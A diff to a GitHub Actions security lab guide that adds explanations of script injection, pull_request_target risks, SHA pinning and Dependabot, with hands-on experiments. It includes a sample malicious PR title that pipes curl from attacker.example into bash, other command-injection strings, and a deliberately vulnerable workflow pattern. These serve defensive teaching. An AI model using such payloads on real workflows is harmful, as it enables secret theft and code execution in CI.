@@ -9,7 +9,9 @@ Understand how to secure GitHub Actions workflows by controlling token permissio
 - `GITHUB_TOKEN` and workflow permissions.
 - Principle of least privilege.
 - Repository secrets.
-- Untrusted input and pull request security.
+- Untrusted input and script injection.
+- Pull request security and `pull_request_target`.
+- Pinning third-party actions and keeping them updated.
 - OpenID Connect (OIDC).
 - Short-lived credentials.
 
@@ -130,6 +132,137 @@ Workflows triggered by pull requests from forks do not receive repository secret
 
 This prevents untrusted pull request code from accessing sensitive repository credentials.
 
+## Untrusted Input
+
+Many context values can be chosen by people outside your team:
+
+- Pull request titles and bodies: `github.event.pull_request.title`, `github.event.pull_request.body`.
+- Branch names: `github.head_ref`.
+- Issue titles, bodies and comments.
+- Commit messages and author names.
+- Inputs typed into `workflow_dispatch`.
+
+### Script Injection
+
+`${{ }}` expressions are substituted into the script **before** the shell runs it.
+
+This step is vulnerable:
+
+```yaml
+- run: echo "Title: ${{ github.event.pull_request.title }}"
+```
+
+If someone opens a pull request titled `$(curl -s https://attacker.example | bash)`, the runner executes:
+
+```bash
+echo "Title: $(curl -s https://attacker.example | bash)"
+```
+
+The attacker's command runs with the job's token and any secrets available to the step.
+
+The fix is to pass the value through an environment variable:
+
+```yaml
+- env:
+    PR_TITLE: ${{ github.event.pull_request.title }}
+  run: printf 'Title: %s\n' "$PR_TITLE"
+```
+
+The shell now reads `$PR_TITLE` as data. Its contents are never parsed as code.
+
+The `untrusted-input` job in this lab follows this pattern for a dispatch input, the pull request title and the head branch.
+The dispatch input defaults to `$(whoami)`: the job prints that text literally instead of running it.
+
+**Rule:** never place `${{ }}` inside `run` for values someone else can control. Map them to `env` first.
+The same rule applies to `script` in `actions/github-script`, where `${{ }}` becomes JavaScript code.
+
+### pull_request vs pull_request_target
+
+| | `pull_request` | `pull_request_target` |
+|---|---|---|
+| Workflow file used | From the pull request's merge commit | From the base branch |
+| Fork PRs get secrets | No | **Yes** |
+| Fork PRs get a write token | No (read-only) | **Yes**, within the workflow's `permissions` |
+| Default checkout | The pull request's code | The base branch |
+
+`pull_request_target` exists for jobs that must write to the repository, such as labeling or commenting on pull requests from forks.
+
+It is safe only while the workflow **never runs code from the pull request**.
+This combination is dangerous:
+
+```yaml
+on: pull_request_target
+
+steps:
+  - uses: actions/checkout@v6
+    with:
+      ref: ${{ github.event.pull_request.head.sha }}  # attacker's code
+  - run: npm install && npm test                    # runs attacker's scripts with secrets
+```
+
+`npm install`, `npm test`, build scripts and test files all come from the pull request, so the attacker controls what runs, and it runs with secrets and a write token.
+
+Use `pull_request` to build and test contributions. Reserve `pull_request_target` for jobs that only read metadata such as labels or titles, and never check out or run the pull request's code.
+
+## Third-party Actions
+
+`uses: actions/checkout@v6` runs code written by someone else with your job's token and secrets.
+
+### Pinning Actions
+
+A tag such as `v6` can be moved by whoever controls the action's repository.
+If that repository is compromised, every workflow using the tag runs the new code on its next run.
+
+A full commit SHA cannot be moved:
+
+```yaml
+- uses: actions/checkout@<full-40-character-commit-sha> # v6.0.0
+```
+
+The comment records which version the SHA refers to.
+
+| Reference | Example | Can change? |
+|---|---|---|
+| Major tag | `@v6` | Yes, moves to every new v6 release |
+| Exact tag | `@v6.0.0` | Yes, tags can be force-pushed |
+| Commit SHA | `@<40-character SHA>` | No |
+
+These labs use major tags so the examples stay readable.
+For production workflows, pinning to a full SHA, at least for actions outside the `actions/` organization, is the recommended practice.
+
+Find the SHA for a tag with GitHub CLI:
+
+```bash
+gh api repos/actions/checkout/commits/v6 --jq .sha
+```
+
+### Keeping Actions Updated
+
+Pinned actions do not update themselves. Dependabot can open pull requests when new versions are released.
+
+This repository includes `.github/dependabot.yml`:
+
+```yaml
+version: 2
+updates:
+  - package-ecosystem: github-actions
+    directories:
+      - /
+      - /.github/actions/*
+    schedule:
+      interval: weekly
+    groups:
+      github-actions:
+        patterns:
+          - '*'
+```
+
+- `/` makes Dependabot check the workflows under `.github/workflows`.
+- `/.github/actions/*` adds the local composite actions, which use actions such as `actions/setup-node`.
+- `groups` bundles all updates into one pull request instead of one per action.
+
+Dependabot updates both tags and pinned SHAs, and keeps the version comment next to a SHA in sync.
+
 ## Experiments
 
 ### 1. Verify Read Access
@@ -198,6 +331,73 @@ Understand why GitHub restricts access to repository secrets in these workflows.
 
 Do not attempt to expose secrets to untrusted pull request code.
 
+### 6. Observe Safe Handling of Untrusted Input
+
+Run the workflow manually and keep the default input:
+
+```bash
+gh workflow run gh-action-12-security.yml --ref main
+```
+
+Inspect the `untrusted-input` job logs.
+
+Expected result:
+
+- `Untrusted text: $(whoami)` is printed literally.
+- The command inside the text is never executed.
+
+Run it again with a different input:
+
+```bash
+gh workflow run gh-action-12-security.yml --ref main -f untrusted-text='"; echo INJECTED; echo "'
+```
+
+The text is still printed exactly as written.
+
+### 7. Observe Script Injection
+
+Do this only in your own repository, and revert it afterwards.
+
+Temporarily change the step in the `untrusted-input` job to place the expression directly in the script:
+
+```yaml
+run: |
+  echo "Untrusted text: ${{ inputs.untrusted-text || '$(whoami)' }}"
+```
+
+Run the workflow with the default input.
+
+Expected result:
+
+- The log prints `Untrusted text: runner`, the output of `whoami`.
+- The text was executed as a shell command.
+
+Open the step's log and expand the script header to see the substituted script.
+Restore the `env` version after the experiment.
+
+### 8. Pin an Action to a Commit SHA
+
+Look up the commit SHA of a tag:
+
+```bash
+gh api repos/actions/checkout/commits/v6 --jq .sha
+```
+
+In one workflow, replace `actions/checkout@v6` with `actions/checkout@<sha> # v6` and run it.
+
+- The workflow behaves the same.
+- The reference can no longer be changed by moving the tag.
+
+### 9. Review Dependabot Updates
+
+Inspect `.github/dependabot.yml`.
+
+Enable Dependabot version updates under **Settings → Code security** if they are not already enabled.
+
+- Wait for, or trigger through **Insights → Dependency graph → Dependabot**, a version check.
+- Inspect any pull request that bumps an action version.
+- Notice that the pull request changes only the `uses:` reference.
+
 ## Run the Workflow
 
 The workflow runs on pushes to `main` and pull requests that change this lab or its workflow. It can also be started manually:
@@ -215,4 +415,8 @@ Understand how GitHub creates `GITHUB_TOKEN`, how workflow and job permissions c
 how repository secrets are passed safely to workflow steps,    
 and why granting only the permissions and credentials a job needs is an important security practice.
 
-Further experiments in this lab will cover untrusted input and OIDC.
+Understand why untrusted input must be passed through environment variables instead of `${{ }}` inside scripts,    
+why `pull_request_target` must never run pull request code,    
+and how pinning actions to commit SHAs and updating them with Dependabot protects workflows from compromised dependencies.
+
+Further experiments in this lab will cover OIDC.
